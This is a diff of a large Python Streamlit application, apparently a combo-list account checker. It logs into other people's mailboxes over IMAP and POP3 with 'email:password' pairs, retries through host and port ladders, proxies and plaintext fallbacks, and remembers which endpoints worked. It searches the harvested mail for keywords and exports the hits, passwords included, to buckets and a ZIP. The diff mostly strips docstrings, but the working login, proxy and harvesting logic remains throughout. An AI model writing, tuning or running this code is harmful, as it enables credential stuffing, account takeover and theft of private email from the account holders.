-    v13.86 FIX KW-EMPTY-1: `empty_n` is read with the other counters, so the
-    empty-mailbox figure survives the reload it belongs to.
-    """
     out = {"lines": [], "rows": [], "counts": {}, "trace": [], "unscanned": [],
            "unscanned_n": 0, "cleared_n": 0, "scanned_n": 0, "skipped_n": 0,
            "empty_n": 0, "saved_at": ""}
@@ -26075,34 +25548,7 @@ def _kw_live_state_load():
                 "empty_n": 0, "saved_at": ""}
     return out
 
-
 def _kw_live_state_save(force=False):
-    """Mirror the panel to this user's own file, atomically and throttled.
-
-    Throttled to one write a second so a fast scan cannot turn the mirror into a
-    disk storm, and forced whenever BOTH lists are empty - which is what makes a
-    clear stick instead of being overwritten by the next paint.
-
-    v13.86 FIX KW-LIVE-2: the stamp is per session now. Held in a module dict it
-    was rebuilt at 0.0 on every script run, so the gate never held and every
-    paint rewrote the whole mirror under the write lock.
-
-    v13.86 FIX KW-LIVE-3: the unscanned list and the three counters are carried
-    too. Without them a reload showed hits with "0 scanned clean" and no amber
-    strip at all.
-
-    v13.86 FIX KW-LIVE-4: the rows go in as well, slim - headers, subject, date,
-    matched-in, keyword counts and the snippet worked out HERE, once, so a restore
-    never has to re-read a body that no longer exists. `full` is not stored: a
-    restored row is a real hit row and renders every column it has. The force
-    condition counts rows too, so a panel holding only rows is still a panel.
-
-    v13.86 FIX KW-SKIP-1: kw_skipped_n is carried beside the other three, so the
-    skipped figure survives a reload with the hits it belongs to.
-
-    v13.86 FIX KW-EMPTY-1: and kw_empty_n is carried beside it for the same
-    reason - the empty-mailbox figure belongs to the same run as the hits.
-    """
     now = time.time()
     try:
         _lines = list(str_lit.session_state.get("kw_hits_results") or [])
@@ -26169,28 +25615,7 @@ def _kw_live_state_save(force=False):
     except Exception:
         pass
 
-
 def _kw_live_state_restore():
-    """Put the mirrored panel back after a reload. Fresh session only.
-
-    v13.86 FIX KW-LIVE-3: FIELD BY FIELD, AND ONLY WHERE THE SESSION IS MISSING IT.
-
-    The old shape bailed out entirely as soon as either list was populated, and
-    block 087's load-time rehydrate populates the row list before the first paint
-    - so the counts, the unscanned strip and the trace were never restored. Each
-    field is filled on its own now, and the return value counts what was filled so
-    the caller can tell "restored something" from "nothing to restore".
-
-    v13.86 FIX KW-LIVE-4: THE DETAIL ROWS COME BACK TOO, BEFORE ANYTHING ELSE. They
-    are what carries From, To and the snippet; the bucket lines restored below are
-    only a fallback and _kw_rows() dedupes them against these. A restored detail
-    row has no body, which is why the snippet is stored in the mirror instead.
-
-    v13.86 FIX KW-EMPTY-1: kw_empty_n is restored with the other three counters.
-
-    The caller decides WHEN (see _kw_painted): once per fresh session, never on a
-    rerun, so live data is never overwritten and a clear is never undone.
-    """
     _state = _kw_live_state_load()
     _got = 0
     try:
@@ -26235,13 +25660,7 @@ def _kw_live_state_restore():
             pass
     return _got
 
-
 def _kw_snippet(body, keywords):
-    """A short window of body text AROUND the first hit. Never raises.
-
-    The point of the snippet is to show the keyword in context, not to show the
-    top of the message - a hit 4 KB into a body is invisible if the top is shown.
-    """
     txt = " ".join(str(body or "").split())
     if not txt:
         return ""
@@ -26257,21 +25676,7 @@ def _kw_snippet(body, keywords):
     return (("…" if start else "") + txt[start:start + _KW_SNIP]
             + ("…" if start + _KW_SNIP < len(txt) else ""))
 
-
 def _kw_parse_line(line):
-    """A bucket line from mailsearch.hit_line() -> the fields it can carry.
-
-    The format is fixed by hit_line():
-    email:password | kw:a(2),b | folder:F | date:D | header|body | subject
-    The combo comes first and alone before the first " | " on purpose - the same
-    split the re-run path uses - so a password containing a pipe cannot break it.
-
-    v13.86 FIX KW-DATE-1: the date field sits between the folder and the
-    matched-in marker, read BY POSITION and BY ITS OWN PREFIX. A line written
-    before this build has no date field at all, so when bits[2] does not start
-    with "date:" the old offsets are used and the date is simply empty - old
-    buckets keep parsing exactly as they did.
-    """
     out = {"email": "", "folder": "", "date": "", "where": "", "subject": "",
            "counts": {}, "total": 0}
     try:
@@ -26306,31 +25711,7 @@ def _kw_parse_line(line):
         pass
     return out
 
-
 def _kw_rehydrate_here():
-    """Refill the panel from this user's newest kw_hits_*.txt. Once per file.
-
-    Block 087 rehydrates at load, but it restores the BUCKET only - the count
-    table the summary is drawn from is not restored, and the cleared-stamp
-    compare can leave the bucket empty while kw_trace survives. The panel was
-    then in the one state nothing guarded: counts=0, rows=0, trace present,
-    which renders as a bare log with no count line above it.
-
-    This is the panel's own last resort. It runs only when both the bucket and
-    the detail ring are empty, it touches one directory, and it never repeats
-    for the same file, so a rerun costs nothing. Everything goes through
-    user_file(), so it can only ever read this user's own hits.
-
-    v13.86 FIX KW-CLEAR-1: IT NEVER CONSULTED THE CLEARED STAMP. The clear button
-    records the file it emptied, but this function refilled straight from that
-    same file on the next rerun - so a clear was undone within one paint. The
-    cleared file is skipped now, and only a newer one (a new scan) is loaded.
-
-    v13.86 FIX KW-LIVE-5: AND THE STAMP IS PER USER. _KW_HEALED was one module
-    dict holding one string, so a second session in the same process saw the
-    first user's file name, believed it had already healed and skipped the count
-    rebuild - leaving hits with no count table.
-    """
     if not str_lit.session_state.get("bb_kw_panel_show"):
         return False
     try:
@@ -26379,30 +25760,7 @@ def _kw_rehydrate_here():
         return False
     return True
 
-
 def _kw_rows():
-    """Newest rows, richest first, and no hit ever dropped.
-
-    TWO sources, because two paths write hits: the reader's manual search stores
-    the FULL hit dicts in kw_hits_detail, and the run path stores only the
-    hit_line() strings in kw_hits_results. A detail row renders every column; a
-    bare line still renders with the columns it carries and says which ones the
-    run path did not capture, so a hit can never be invisible.
-
-    v13.86 FIX KW-LIVE-4: A RESTORED DETAIL ROW IS A DETAIL ROW. It has no body -
-    the mirror carries a snippet instead - so the snippet falls back to the
-    stored one instead of being overwritten by the empty body. The dedupe key is
-    account+folder+DATE+subject[:90]: the date separates two mails that share a
-    subject, and the 90 is hit_line()'s own cut, so a detail row and its own
-    bucket line still collapse into one instead of both being drawn.
-
-    v13.86 FIX KW-PAINT-4: ONLY THE NEWEST _KW_ROW_PARSE_MAX LINES ARE PARSED.
-    kw_hits_results can hold KW_BUCKET_MAX (5000) and every line went through
-    _kw_parse_line() on EVERY paint - 5000 splits per frame, ~50 frames a minute,
-    on the script thread, while the run was trying to use the same thread. The
-    panel only ever draws the newest _KW_ROW_CAP rows and the bucket file keeps
-    all 5000, so parsing the tail is enough.
-    """
     try:
         detail = list(str_lit.session_state.get("kw_hits_detail") or [])
         lines = list(str_lit.session_state.get("kw_hits_results") or [])
@@ -26441,21 +25799,7 @@ def _kw_rows():
         rows.append(p)
     return rows
 
-
 def _kw_hit_html(row):
-    """One hit -> a wrapping block. Every value escaped, nothing truncated away.
-
-    Built by CONCATENATION only, so no CSS character can ever be read as a
-    format spec - the same rule _kw_hits_html and _kw_trace_html follow.
-
-    v13.86 FIX KW-PANEL-7: THE TWO STYLE STRINGS WERE BUILT ONCE, ABOVE THE
-    LOOP, FROM `lbl` AND `val` - WHICH DO NOT EXIST THERE. Both names are bound
-    by the generator expression, not by this function's scope, so the first hit
-    raised NameError: name 'lbl' is not defined and the whole page died with it:
-    render_kw_panel() is called at MODULE level (the first paint below, and
-    again from block 106 after every scan), so the error took the hero, the
-    sidebar and every result down. They are built per pair now, by _cell().
-    """
     kw = ", ".join(("%s ×%d" % (k, v)) if v else str(k)
                    for k, v in (row.get("counts") or {}).items()) or "?"
     pairs = [
@@ -26484,48 +25828,7 @@ def _kw_hit_html(row):
             "margin:0 0 8px 0;background:rgba(139,92,246,.07);"
             "border-radius:6px'>" + body + "</div>")
 
-
 def _kw_hits_html(rows, counts):
-    """The whole hit panel as ONE html block: counts, unscanned strip, rows.
-
-    No % operator anywhere in the CSS - the two places that do format use % only
-    on an escaped fragment that carries no CSS of its own.
-
-    v13.86 FIX KW-UNSCANNED-2: THE SUMMARY IS THREE-WAY. "N hit message(s)" alone
-    let a never-opened account hide inside the total. The line now carries hit /
-    scanned-clean / unscanned, and when anything is unscanned an amber strip
-    names the accounts. The strip is a list, not a button - the button lives
-    under the panel, because an html block cannot raise a Streamlit event.
-
-    v13.86 FIX KW-SCAN-TAIL-1: AND A FOURTH FIGURE - STILL SCANNING. The queue
-    outlives the run, so "N hit / N clean / N unscanned" alone still hides the
-    accounts that are neither: accepted, queued, and not finished. kw_pending()
-    is the in-flight count, read here so the number is on screen while it is
-    true and gone when it reaches zero.
-
-    v13.86 FIX KW-SKIP-1: AND A FIFTH - SKIPPED BY LIST. A mail the skip list
-    removed is neither a hit nor clean, so it is its own figure beside the rest.
-
-    v13.86 FIX KW-COUNT-1: AND THE FOURTH FIGURE NOW KNOWS WHEN THE RUN IS OVER.
-    kw_pending() is non-zero for as long as any scan is queued, which outlasts the
-    run - so at the instant block 106 printed "Check Complete" the line above it
-    still said "3 still scanning", because the drain had not been given the chance
-    to settle. kw_scan_settled is set by block 106's finally AFTER kw_drain(45s)
-    returns; while it is unset the figure reads "still scanning", once it is set
-    it reads "queued" and the footer note says the run is finished and the rest
-    lands on the next load.
-
-    v13.86 FIX KW-PAINT-1: AND THE ROW BLOCK IS BOUNDED. Every row used to be
-    emitted, so a large run put thousands of html blocks into one delta on every
-    paint. _KW_ROW_CAP is applied to the drawn list only; the footer says
-    how many of how many, and the bucket and the ZIP still carry every line.
-
-    v13.86 FIX KW-EMPTY-3: AND THE CLEAN AND EMPTY FIGURES ARE ONE. kw_cleared_n
-    already counts an empty mailbox as a finished non-hit, so subtracting
-    kw_empty_n to print a separate "clean" number was a distinction the reader
-    had to hold in their head to no purpose. The line prints kw_cleared_n once,
-    as "scanned, no hit found", and the empty segment is gone.
-    """
     _occ = (sum(int(v or 0) for v in counts.values())
             or sum(int(r.get("total") or 0) for r in rows))
     _kws = counts or {k: 1 for r in rows for k in (r.get("counts") or {})}
@@ -26549,32 +25852,15 @@ def _kw_hits_html(rows, counts):
         _pend_n = int(kw_pending() or 0)
     except Exception:
         _pend_n = 0
-    # @@SUB 105.1 KW_HITS_SETTLED_READ
     try:
         _settled = bool(str_lit.session_state.get("kw_scan_settled"))
     except Exception:
         _settled = False
-    # v13.86 FIX KW-COUNT-2: the leftover count is captured at settle time, so the
-    # explanation can outlive the run even though the figure now clears itself.
     try:
         _left_n = int(str_lit.session_state.get("kw_scan_left") or 0)
     except Exception:
         _left_n = 0
-    # v13.86 FIX KW-POOL-2: THE FIGURE IS NO LONGER FORCED TO ZERO ON SETTLE.
-    # `if _settled: _pend_n = 0` was the whole of "the indicator vanished", and
-    # settle zeroed the counter itself as well - so the scans that outlive the run
-    # by design (they keep going, block 105 drains them on every load) became
-    # invisible the moment the run ended. The counter is real now and settles on
-    # its own, so the figure stays on the line while anything is still being read
-    # and drops off when the queue really is empty.
-    # v13.86 FIX KW-COUNT-4: and the word still follows the flag, because the same
-    # queue means something different once the run has stopped.
     _pend_word = "still being read" if _settled else "still scanning"
-    # KW-COUNT-3: THE HEADLINE COUNT IS THE STORED TOTAL, NOT THE DRAWN ONE. It
-    # was len(rows), so the moment a selector narrowed the view the line claimed
-    # the run had found fewer hits than it had. The bucket is the run; rows is
-    # only what survived the filter. The filtered figure keeps a "shown" segment
-    # whenever the two differ, so neither number is lost and neither lies.
     try:
         _stored_n = len(str_lit.session_state.get("kw_hits_results") or [])
     except Exception:
@@ -26587,7 +25873,6 @@ def _kw_hits_html(rows, counts):
            if len(rows) != _hit_n else "")
         + " &middot; <b>" + str(_occ)
         + "</b> occurrence(s) across <b>" + str(len(_kws)) + "</b> keyword(s)"
-        # KW-EMPTY-3: one figure, both outcomes. No empty segment.
         + " &middot; <b>" + str(_clear_n) + "</b> scanned, no hit found"
         + ((" &middot; <b>" + str(_skip_n) + "</b> skipped by list")
            if _skip_n else "")
@@ -26597,7 +25882,6 @@ def _kw_hits_html(rows, counts):
             + "</b> " + _pend_word) if _pend_n else "")
         + "</div>"
     ]
-    # @@ENDSUB 105.1
     if _unsc_n:
         try:
             _ul = list(str_lit.session_state.get("kw_unscanned") or [])
@@ -26644,22 +25928,14 @@ def _kw_hits_html(rows, counts):
                       + str(len(rows)))
                    + ", the box scrolls. The Keyword Hits bucket and the ZIP "
                    "carry every line.</div>")
-    # @@SUB 105.2 KW_HITS_NO_ROWS_GUARD
     elif (not _unsc_n and not _pend_n and not _left_n and not _empty_n
           and len(str_lit.session_state.get("kw_hits_results") or [])):
-        # @@ENDSUB 105.2
         _n = len(str_lit.session_state.get("kw_hits_results") or [])
         out.append("<div style='font-size:11.5px;opacity:.8'>" + str(_n)
                    + " hit line(s) are stored but none of them could be read as a "
                    "hit - the count table above is what the bucket does say. The "
                    "lines themselves are intact in the bucket and in the ZIP."
                    "</div>")
-    # @@SUB 105.3 KW_HITS_PENDING_NOTE
-    # v13.86 FIX KW-POOL-2: THE NOTE FOLLOWS THE LIVE FIGURE, NOT THE SETTLED-ONCE
-    # ONE. It was gated on `_left_n`, which is frozen at settle, so it sat on the
-    # page for ever after the run - including over a queue that had already
-    # emptied. Gating on `_pend_n` means it appears only while scans are genuinely
-    # still outstanding and clears itself when the last one lands.
     if _settled:
         if _pend_n:
             out.append(
@@ -26684,24 +25960,7 @@ def _kw_hits_html(rows, counts):
             "</div>")
     return "".join(out)
 
-
-# @@ENDSUB 105.3
-
-
 def _kw_trace_html(trace):
-    """The scan log as ONE html block, at full opacity, with its own scroller.
-
-    Concatenation only - no % operator ever touches a CSS string here, and every
-    declaration keeps its own semicolon. That is what ends
-    "ValueError: unsupported format character ';' (0x3b)": the sheet carries
-    max-width:100%; and a % format on it reads the % as a spec and the ; as the
-    rejected character. It is also drawn as HTML rather than st.code, so it does
-    not read as a disabled grey box while a run is working.
-
-    v13.86 FIX KW-PAINT-1: and it draws the newest _KW_TRACE_CAP (200) lines
-    instead of every line. The export slot and the save button still carry the
-    whole log; 200 lines is more than the scroller can show at once anyway.
-    """
     _tr = trace[-_KW_TRACE_CAP:] if _KW_TRACE_CAP else trace
     return ("<div style='max-height:300px;overflow-y:auto;"
             "overflow-x:hidden;max-width:100%;"
@@ -26716,39 +25975,13 @@ def _kw_trace_html(trace):
             "scan trace &middot; " + str(len(_tr)) + " line(s) - the newest "
             + str(len(_tr)) + " of " + str(len(trace)) + "</div>")
 
-
-# ---- v13.86 FIX KW-PLAIN-1 / KW-PROVEN-1 / KW-OPEN-2..6: THE TRANSPORT LADDER -
-# Block 087's openers are kept as the BASE and called by name when the rung
-# builder produces nothing, so nothing in 087 has to change and nothing here
-# duplicates their body. The names are captured first, because the wrapper is
-# installed under the original name afterwards and would otherwise resolve to
-# itself.
 _kw_imap_open_base = _kw_imap_open
 _kw_pop_open_base = _kw_pop_open
 
-
 def _kw_domain_of(email):
-    """The lower-case domain of a combo's address, or ""."""
     return str(email or "").split("@")[-1].strip().lower()
 
-
 def _kw_endpoint_get(dom, proto):
-    """The endpoint another account on THIS domain already logged in on, or None.
-
-    v13.86 FIX KW-OPEN-4: the working endpoint was known inside a run and shared
-    with nobody, so eight gci.net accounts produced six scans and two unscanned
-    ones that walked the same dead ladder the first had just walked. This is the
-    memory that ends it: (domain) -> (host, port, mode, proto, ts), per user,
-    process-lifetime, TTL _KW_ENDPOINT_TTL, capped at _KW_ENDPOINT_MAX.
-
-    Per user on purpose - a domain's endpoint is the same answer for everybody,
-    but _user_state() is already the per-user table block 039 heals and it costs
-    one dict fetch. A setdefault key survives the heal, exactly like
-    failed_domain_cache.
-
-    A stale or wrong entry cannot hurt: it is tried FIRST and the ladder falls
-    straight through it on failure.
-    """
     if not dom:
         return None
     try:
@@ -26772,16 +26005,7 @@ def _kw_endpoint_get(dom, proto):
     return {"host": str(rec["host"]), "port": port,
             "mode": str(rec.get("mode") or "plain")}
 
-
 def _kw_endpoint_put(dom, proto, rung):
-    """Remember the endpoint that just logged in, for every later account here.
-
-    v13.86 FIX KW-OPEN-4: called on EVERY success, from both openers, so the
-    memory is refreshed rather than inherited. Oldest entries are dropped past
-    _KW_ENDPOINT_MAX, so the table cannot grow with the domains seen.
-
-    `rung` is (host, port, mode) as the ladder builds it.
-    """
     if not dom or not rung:
         return
     try:
@@ -26803,16 +26027,13 @@ def _kw_endpoint_put(dom, proto, rung):
     except Exception:
         pass
 
-
 def _kw_proven_path():
     try:
         return user_file("kw_proven.json")
     except Exception:
         return "kw_proven.json"
 
-
 def _kw_proven_load():
-    """Load this user's proven endpoints from disk into session_state."""
     path = _kw_proven_path()
     try:
         if not os.path.exists(path):
@@ -26835,9 +26056,7 @@ def _kw_proven_load():
     except Exception:
         return dict(str_lit.session_state.get("kw_proven") or {})
 
-
 def _kw_proven_save():
-    """Persist session kw_proven for this user."""
     path = _kw_proven_path()
     try:
         data = dict(str_lit.session_state.get("kw_proven") or {})
@@ -26849,9 +26068,7 @@ def _kw_proven_save():
     except Exception:
         pass
 
-
 def _kw_hydrate_proven_from_reports(combos=None):
-    """Fill kw_proven from VALID/APP rows in report_entries (Host:/Port:)."""
     try:
         rows = list(str_lit.session_state.get("report_entries") or [])
     except Exception:
@@ -26904,19 +26121,7 @@ def _kw_hydrate_proven_from_reports(combos=None):
         pass
     return cur
 
-
 def _kw_proven_get(email, proven=None):
-    """The endpoint this account's verdict was won on, or None.
-
-    v13.86 FIX KW-PROVEN-1: written by _kw_note_proven() from the verdict detail
-    in block 106. Read defensively - a session that never recorded one, or a
-    detail in a shape this cannot parse, simply yields None and the opener falls
-    back to the base ladder.
-
-    v13.86 FIX KW-OPEN-3: the per-run job map handed in by the script thread wins
-    over the session copy, so a worker never has to touch session_state to read
-    it and a stale session entry cannot shadow the run's own record.
-    """
     if isinstance(proven, dict):
         _p = proven.get(str(email or "").strip().lower())
         if isinstance(_p, dict) and _p.get("host"):
@@ -26941,25 +26146,7 @@ def _kw_proven_get(email, proven=None):
         pass
     return None
 
-
 def _kw_note_proven(combo, detail):
-    """Record the host:port:transport a verdict was actually won on.
-
-    v13.86 FIX KW-PROVEN-1: THE SCAN USED TO THROW THIS AWAY. It re-derived the
-    hosts from get_servers() and started at the top of the ladder, so the winning
-    endpoint the verification had just used - often after eight dead rungs - was
-    paid for a second time by the scan. The detail string carries it as
-    "Host: <host> | Port: <port>" plus a STARTTLS marker when that was the rung.
-
-    The protocol and the mode are read from the PORT, which is the only part that
-    cannot be ambiguous, and an unparseable detail records nothing.
-
-    Keyed by the email, oldest dropped past _KW_PROVEN_MAX, reset with the run.
-
-    v13.86 FIX KW-OPEN-4: and the DOMAIN is stamped with it at the same time, so
-    the very first account to scan on a domain also seeds the domain memory -
-    the endpoint is proved by a verdict, not by a lucky dial.
-    """
     txt = str(detail or "")
     if not txt:
         return
@@ -27008,21 +26195,7 @@ def _kw_note_proven(combo, detail):
     except Exception:
         pass
 
-
 def _kw_imap_rungs(email, hosts, proven=None):
-    """The ordered, DEDUPED (host, port, mode) ladder for one IMAP open.
-
-    v13.86 FIX KW-OPEN-3: THE ORDER IS THE FIX. Proven endpoint, then this
-    domain's cached endpoint, then the top four hosts on 993 and 143. Nothing is
-    dialled twice: the key is host|port, so a proven host:143 keeps its proven
-    mode and the ladder's own 143 starttls rung for the same host is skipped -
-    which is exactly what "come back to 143" means. The old code walked off to
-    993 and mail.<domain> and never returned to the port that answers.
-
-    Four hosts is deliberate. The old ladder dialled every discovered host on
-    both modes before the plaintext tail, so a six-host domain spent its whole
-    allowance on names nobody had ever answered from.
-    """
     out, seen = [], set()
 
     def _add(host, port, mode):
@@ -27050,15 +26223,7 @@ def _kw_imap_rungs(email, hosts, proven=None):
         _add(_h, 143, "starttls")
     return out
 
-
 def _kw_pop_rungs(email, hosts, proven=None):
-    """The POP3 twin of _kw_imap_rungs(). 995 SSL, then 110 plain.
-
-    v13.86 FIX KW-OPEN-3: same dedupe and same order. The plaintext 110 rungs are
-    part of the same list here rather than a separate tail, because POP3 has no
-    second mode to fall back to - 110 IS the fallback, so it is budgeted with the
-    rest instead of inheriting what is left.
-    """
     out, seen = [], set()
 
     def _add(host, port, mode):
@@ -27086,20 +26251,7 @@ def _kw_pop_rungs(email, hosts, proven=None):
         _add(_h, 110, "plain")
     return out
 
-
 def _kw_egress(proxies):
-    """Direct first, then ONE proxy. Never two.
-
-    v13.86 FIX KW-OPEN-2: the old loop ran direct -> proxy -> proxy for EVERY
-    rung, so one rung cost three dials and ~12s of the allowance was a proxy
-    that had already refused the previous rung. The sampled pool is tried for
-    its first entry only; a second proxy on the same host buys almost nothing
-    and costs the whole tail.
-
-    v13.86 FIX KW-OPEN-6: a proxy that answers ProxyPortBlocked is dropped for
-    THAT PORT for the rest of the open (see the callers), because a 403 on a
-    blocked destination port cannot change on the next rung.
-    """
     eg = [None]
     for _p in (proxies or []):
         if _p and _p not in eg:
@@ -27107,18 +26259,7 @@ def _kw_egress(proxies):
             break
     return eg
 
-
 def _kw_imap_try(host, port, mode, px, email, password, ins, to=None):
-    """One IMAP dial -> (mail, err_text, err_obj). The mail object is LIVE.
-
-    v13.86 FIX KW-OPEN-5: the mode comes from the rung, not from a hardcoded
-    branch, so a proven "plain 143" rung is dialled PLAIN and not silently
-    upgraded to STARTTLS on a server that just refused it.
-
-    KW-RETRY-2: `to` lets a retry dial carry an ESCALATED timeout. A host that
-    answers on the third try needs longer than the first dial's allowance, and
-    repeating the same ten seconds was not a retry, it was the same attempt.
-    """
     _to = int(to or KW_CONNECT_TIMEOUT)
     mail = None
     try:
@@ -27142,13 +26283,7 @@ def _kw_imap_try(host, port, mode, px, email, password, ins, to=None):
                 pass
         return None, "%s: %s" % (type(e).__name__, e), e
 
-
 def _kw_pop_try(host, port, mode, px, email, password, ins, to=None):
-    """One POP3 dial -> (mail, err_text, err_obj). The mail object is LIVE.
-
-    KW-RETRY-2: `to` is the retry's escalated timeout, exactly as in the IMAP
-    twin.
-    """
     _to = int(to or KW_CONNECT_TIMEOUT)
     mail = None
     try:
@@ -27174,26 +26309,7 @@ def _kw_pop_try(host, port, mode, px, email, password, ins, to=None):
                 pass
         return None, "%s: %s" % (type(e).__name__, e), e
 
-
 def _kw_imap_open_proven(email, password, hosts, proxies, trace, ins, proven=None):
-    """Verdict endpoint, domain memory, short ladder, plaintext tail. One round.
-
-    v13.86 FIX KW-PROVEN-1: the proven endpoint is tried FIRST on the exact port
-    and mode the verdict used.
-    v13.86 FIX KW-OPEN-3: and this domain's cached endpoint right behind it, so
-    the second and third account on a domain do not pay the ladder the first one
-    already paid.
-    v13.86 FIX KW-PLAIN-1: plaintext 143 after the ladder, for providers that
-    refuse 993 and STARTTLS.
-    v13.86 FIX KW-OPEN-2: ONE round. The old two-round sweep re-dialled the same
-    endpoint six times before moving.
-    v13.86 FIX KW-OPEN-5: a wall of _KW_OPEN_BUDGET with the plaintext tail
-    reserved by _KW_PLAIN_FLOOR, so the tail is always entered with real time.
-    v13.86 FIX KW-OPEN-6: ProxyPortBlocked advances instead of rotating.
-
-    `proven` is the per-run job map from the script thread; the session copy is
-    the fallback. Returns (mail, "") or (None, reason).
-    """
     rungs = _kw_imap_rungs(email, hosts, proven)
     if not rungs:
         return _kw_imap_open_base(email, password, hosts, proxies, trace, ins)
@@ -27205,7 +26321,7 @@ def _kw_imap_open_proven(email, password, hosts, proxies, trace, ins, proven=Non
     hard = t0 + _KW_OPEN_BUDGET
     tail_at = hard - _KW_PLAIN_FLOOR
     dials = 0
-    best = None          # (rung, was_timeout)
+    best = None
     head = rungs[:_KW_OPEN_DIALS]
 
     for rung in head:
@@ -27238,14 +26354,6 @@ def _kw_imap_open_proven(email, password, hosts, proxies, trace, ins, proven=Non
                 blocked.add("%s|%d" % (px, port))
                 break
 
-    # ---- round 2: the BEST rung only, on a floor of its own ------------------
-    # KW-RETRY-2: THE GATE WAS (tail_at - now) > 4.0, so by the time the head had
-    # spent its twelve dials there was usually nothing left and the one rung
-    # closest to working was never retried. That is exactly the fuse.net case -
-    # the same host opens on the second or third dial, and the scan gave it one.
-    # The retry holds its own allowance past the open budget and dials with an
-    # ESCALATED timeout, because a host that needs twenty seconds never got them
-    # from a ten-second dial repeated at ten.
     _retry_hard = hard + _KW_RETRY_FLOOR
     if best is not None and best[1] and time.time() < _retry_hard:
         host, port, mode = best[0]
@@ -27275,12 +26383,6 @@ def _kw_imap_open_proven(email, password, hosts, proxies, trace, ins, proven=Non
                 blocked.add("%s|%d" % (px, port))
                 break
 
-    # ---- the plaintext tail, on a wall of its own ----------------------------
-    # KW-PLAIN-2: the tail used to inherit the seven seconds _KW_PLAIN_FLOOR
-    # leaves, which is one dial at KW_CONNECT_TIMEOUT and often less. Its wall is
-    # the LATER of the open budget and _KW_PLAIN_BUDGET from here, so the tail
-    # always gets a real turn of its own - and it is still capped by
-    # _KW_PLAIN_DIALS, so it cannot become the whole open.
     tail_hard = max(hard, time.time() + _KW_PLAIN_BUDGET)
     n = 0
     for host in [h for h in (hosts or []) if h][:4]:
@@ -27306,14 +26408,6 @@ def _kw_imap_open_proven(email, password, hosts, proxies, trace, ins, proven=Non
                 blocked.add("%s|%d" % (px, 143))
                 continue
 
-    # ---- KW-PROVEN-2: ONE LAST DIRECT DIAL OF THE ENDPOINT THAT PROVED -------
-    # The verdict opened this endpoint. Whatever the ladder just did, the fact
-    # that a verification logged in on it a moment ago outranks every rung that
-    # timed out, and it is the one endpoint on the account that is KNOWN to work.
-    # It runs here, after the whole ladder has cooled, DIRECT and ONCE, on the
-    # retry floor's allowance with an escalated timeout - never skipped, because
-    # a "duplicate" dial of the proven endpoint is the cheapest thing in this
-    # function and skipping it is what left accounts unscanned.
     _pv = _kw_proven_get(email, proven)
     if _pv and _pv.get("proto") == "imap" and time.time() < _retry_hard:
         _ph, _pp, _pm = _pv["host"], int(_pv["port"]), _pv.get("mode") or "ssl"
@@ -27337,14 +26431,7 @@ def _kw_imap_open_proven(email, password, hosts, proxies, trace, ins, proven=Non
     trace("WARN", "imap", "open budget spent - giving up on IMAP")
     return None, "no IMAP host accepted the login"
 
-
 def _kw_pop_open_proven(email, password, hosts, proxies, trace, ins, proven=None):
-    """POP3 twin of _kw_imap_open_proven. Same wall, same memory, same advance.
-
-    v13.86 FIX KW-OPEN-5: this is a SEPARATE call with its own wall, which is the
-    other half of the budget fix - the IMAP opener can no longer spend the whole
-    allowance before POP3 is reached.
-    """
     rungs = _kw_pop_rungs(email, hosts, proven)
     if not rungs:
         return _kw_pop_open_base(email, password, hosts, proxies, trace, ins)
@@ -27388,8 +26475,6 @@ def _kw_pop_open_proven(email, password, hosts, proxies, trace, ins, proven=None
                 blocked.add("%s|%d" % (px, port))
                 break
 
-    # KW-RETRY-2: the POP3 twin of the IMAP retry floor - its own allowance and
-    # an escalated timeout, so the best rung is actually retried.
     _retry_hard = hard + _KW_RETRY_FLOOR
     if best is not None and best[1] and time.time() < _retry_hard:
         host, port, mode = best[0]
@@ -27419,9 +26504,6 @@ def _kw_pop_open_proven(email, password, hosts, proxies, trace, ins, proven=None
                 blocked.add("%s|%d" % (px, port))
                 break
 
-    # ---- the 110 tail, on a wall of its own ---------------------------------
-    # KW-PLAIN-2: the POP3 twin of the IMAP tail wall - the later of the open
-    # budget and _KW_PLAIN_BUDGET from here, still capped by _KW_PLAIN_DIALS.
     tail_hard = max(hard, time.time() + _KW_PLAIN_BUDGET)
     n = 0
     for host in [h for h in (hosts or []) if h][:4]:
@@ -27443,13 +26525,10 @@ def _kw_pop_open_proven(email, password, hosts, proxies, trace, ins, proven=None
                 return mail, ""
             trace("WARN", "pop", "%s:110 plain %s %s"
                   % (host, tag, type(obj).__name__ if obj else err))
-            # KW-OPEN-6: a blocked port cannot change on the next host either -
-            # the proxy is dropped for 110 for the rest of this open.
             if isinstance(obj, ProxyPortBlocked):
                 blocked.add("%s|%d" % (px, 110))
                 continue
 
-    # ---- KW-PROVEN-2: the POP3 last resort, same rule as the IMAP opener -----
     _pv = _kw_proven_get(email, proven)
     if _pv and _pv.get("proto") == "pop" and time.time() < _retry_hard:
         _ph, _pp, _pm = _pv["host"], int(_pv["port"]), _pv.get("mode") or "ssl"
@@ -27473,53 +26552,17 @@ def _kw_pop_open_proven(email, password, hosts, proxies, trace, ins, proven=None
     trace("WARN", "pop", "open budget spent - giving up on POP3")
     return None, "no POP3 host accepted the login"
 
-
-# The install. Block 087's _kw_scan_pure() looks these two names up as globals at
-# CALL time, and this block runs before any scan can be submitted, so the wrappers
-# are what every scan from here on resolves.
 _kw_imap_open = _kw_imap_open_proven
 _kw_pop_open = _kw_pop_open_proven
 
 # @@SUB 087.7 KW_SCAN_READ_ALLOWANCE
-# v13.86 FIX KW-SCAN-READ-1: THE SCAN RAN ON THE DIAL'S READ ALLOWANCE.
-#
-# _kw_imap_try and _kw_pop_try open with KW_CONNECT_TIMEOUT (10) and
-# tls_connect() turns that into a READ allowance of max(3.0, min(
-# READ_FLOOR_DEFAULT 15.0, 10 * 0.9)) = 9 seconds, which stays on the live
-# socket. The dial is fine at that - the trace shows a dead IMAP host answering
-# nothing in ~12s, which is the host, not the allowance. What is NOT fine is
-# that the session is then handed straight to the scan, so the select, the
-# search and EVERY body fetch run on the same 9-second read. One slow message
-# mid-window ends the account with a TimeoutError that reads as "could not be
-# opened", and the whole mailbox is written off.
-#
-# So the dial is left exactly as it is and only the LIVE socket is re-armed,
-# once the login has landed: _KW_SCAN_READ_TO (30s) covers the reading that
-# follows, and the connect-phase allowance stops being spent on it.
-#
-# The walls are widened a little to match, because the dial cost has not
-# changed and the plaintext/POP3 tail still has to get a turn after six dead
-# IMAP rungs: open budget 60 -> 75, plaintext floor 7 -> 10, retry floor
-# 14 -> 16, POP3 wall 28 -> 35. Only a failing account pays any of it.
-#
-# The helpers are wrapped, not rewritten. The openers resolve _kw_imap_try and
-# _kw_pop_try as globals at CALL time, so the rebind at the bottom of this sub
-# is what every dial from here on resolves. Block 087 is untouched.
